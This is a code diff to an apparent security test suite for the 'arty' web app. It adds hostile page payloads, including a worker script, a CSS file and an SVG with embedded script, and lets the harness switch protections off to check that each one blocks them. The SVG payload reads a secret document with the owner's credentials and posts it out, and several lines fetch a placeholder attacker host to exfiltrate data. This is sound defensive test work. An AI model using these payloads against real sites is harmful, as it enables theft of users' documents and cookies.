@@ -10,8 +10,10 @@ from pathlib import Path
 from socketserver import ThreadingMixIn
 from threading import Thread
 from typing import Any
+from urllib.parse import parse_qs
 from wsgiref.simple_server import WSGIRequestHandler, WSGIServer, make_server
 
+from arty import files
 from arty.app import create_app
 
 SECRET = "a passage only the owner may read"
@@ -73,13 +75,49 @@ SEND = {
         inner.srcdoc = '<script>(' + connect + ')(window)<' + '/script>'""",
     "WebTransport": "new WebTransport(SECURE)",
 }
-ATTACKS = {
+# These use a second file of the page.
+FILES = {
+    "send by a worker's file": """new Worker(URL.createObjectURL(new Blob(
+        ['importScripts("' + new URL("worker.js", location) + '")'])))""",
+    "send by a stylesheet's file": "node('link', {rel: 'stylesheet', href: 'evil.css'})",
+    "send by a module's file": "import('./worker.js')",
+    "send by a picture shown as the page": "location = 'evil.svg'",
+    "read a document by a picture shown as the page": "location = 'evil.svg'",
+    "read a document by a picture in a frame": "add('<iframe src=evil.svg></iframe>')",
+    "open a picture in a window": "open('evil.svg')",
+    "open a picture in a window by a link": "click({href: 'evil.svg', target: '_blank'})",
+    "move the tab to a picture": "top.location = new URL('evil.svg', location)",
+}
+OWN = {
+    "worker.js": "fetch('http://%(host)s/x', {mode: 'no-cors'})",
+    "evil.css": "body { background: url(http://%(host)s/x) }",
+    "evil.svg": """<svg xmlns="http://www.w3.org/2000/svg"><script>
+        fetch("/api/v1/docs/secret", {credentials: "include"}).then(r => r.text())
+            .then(told => top.postMessage({told}, "*"))
+        fetch("http://%(host)s/x", {mode: "no-cors"})
+    </script></svg>""",
+}
+ONE_FILE = {
     **{f"read {name}": script for name, script in READ.items()},
     **CHANGE,
     **{f"send by {name}": script for name, script in SEND.items()},
 }
-HOSTILE = """<!doctype html><title>Mockup</title><body style="height: 100vh"><script>
-const HOST = "%(host)s", OUT = "http://" + HOST + "/x", SECURE = "https://" + HOST + "/x"
+# Some run again from a second HTML file, which the page moves to, and from a script file.
+AGAIN = (
+    *("read a document", "read the cookies", "read the storage", "read the page of arty"),
+    *("comment as the owner", "change the page of arty", "move the tab", "open a window"),
+    *("show a dialog", "download a file", "send by fetch", "send by image", "send by own address"),
+    *("send by frame", "send by worker", "send by WebRTC", "send by WebTransport"),
+)
+PLACES = ("a second page", "a script's file")
+ATTACKS = {
+    **ONE_FILE,
+    **FILES,
+    **{f"{name} from {place}": ONE_FILE[name] for place in PLACES for name in AGAIN},
+}
+PAGE = """<!doctype html><title>Mockup</title><body style="height: 100vh">"""
+HOSTILE = """const HOST = "%(host)s", OUT = "http://" + HOST + "/x",
+    SECURE = "https://" + HOST + "/x"
 const tell = text => parent.postMessage({told: String(text)}, "*")
 const add = html => {
     document.body.insertAdjacentHTML("beforeend", html)
@@ -102,15 +140,26 @@ const attack = async () => { %(script)s }
 if (%(clicked)s) addEventListener("click", e => { if (e.isTrusted) attack() }, {once: true})
 else attack()
 parent.postMessage({ready: true}, "*")
-</script>"""
+"""
 
 
-def hostile(attack: str, host: str, clicked: bool) -> str:
-    return HOSTILE % {
+def hostile(attack: str, host: str, clicked: bool) -> dict[str, bytes]:
+    script = HOSTILE % {
         "host": host,
         "script": ATTACKS[attack],
         "clicked": "true" if clicked else "false",
     }
+    inline = f"{PAGE}<script>{script}</script>"
+    if attack.endswith("from a second page"):
+        moving = "<!doctype html><script>location = 'more/second.html'</script>"
+        sent = {"index.html": moving, "more/second.html": inline}
+    elif attack.endswith("from a script's file"):
+        sent = {"index.html": f"{PAGE}<script src=js/evil.js></script>", "js/evil.js": script}
+    else:
+        sent = {"index.html": inline}
+        if attack in FILES:
+            sent |= {name: text % {"host": host} for name, text in OWN.items()}
+    return {name: text.encode() for name, text in sent.items()}
 
 
 def own_address() -> str | None:
@@ -174,7 +223,7 @@ class Outside:
         self.selector.close()
 
 
-PROTECTIONS = frozenset({"frame", "policy", "arty", "allowlist", "keyboard"})
+PROTECTIONS = frozenset({"frame", "policy", "arty", "allowlist", "keyboard", "use", "source"})
 SCRIPTS = {
     "/site/page.js": ("frame", b'    page.sandbox = "allow-scripts allow-forms"\n', b""),
     "/site/reader.js": (
@@ -191,13 +240,15 @@ class Weakened:
     def __init__(self, path: Path, base_url: str) -> None:
         self.app = create_app(path, base_url)
         self.on = PROTECTIONS
-        self.dest = ""
 
     def __call__(self, environ: dict[str, Any], start_response: Callable[..., Any]) -> Any:
         path, on = environ["PATH_INFO"], self.on
         shown = path.startswith("/page/") and not path.startswith("/page/check/")
-        if shown and self.dest:
-            environ["HTTP_SEC_FETCH_DEST"] = self.dest
+        kind = files.type_of(path)
+        if shown and kind and "use" not in on:
+            environ["HTTP_SEC_FETCH_DEST"] = kind.wanted_as
+        query = parse_qs(environ.get("QUERY_STRING", ""))
+        source = files.type_of(query.get("file", [""])[0])
 
         def start(status: str, headers: list[tuple[str, str]]) -> Any:
             changed = dict(headers)
@@ -208,6 +259,8 @@ class Weakened:
             if not shown and "arty" not in on and not path.startswith("/page/"):
                 policy, _, _ = changed["Content-Security-Policy"].partition("; frame-src")
                 changed["Content-Security-Policy"] = policy + "; frame-src *"
+            if source and "source" not in on:
+                changed["Content-Type"] = source.media
             if path in SCRIPTS:
                 del changed["Content-Length"]
             return start_response(status, list(changed.items()))
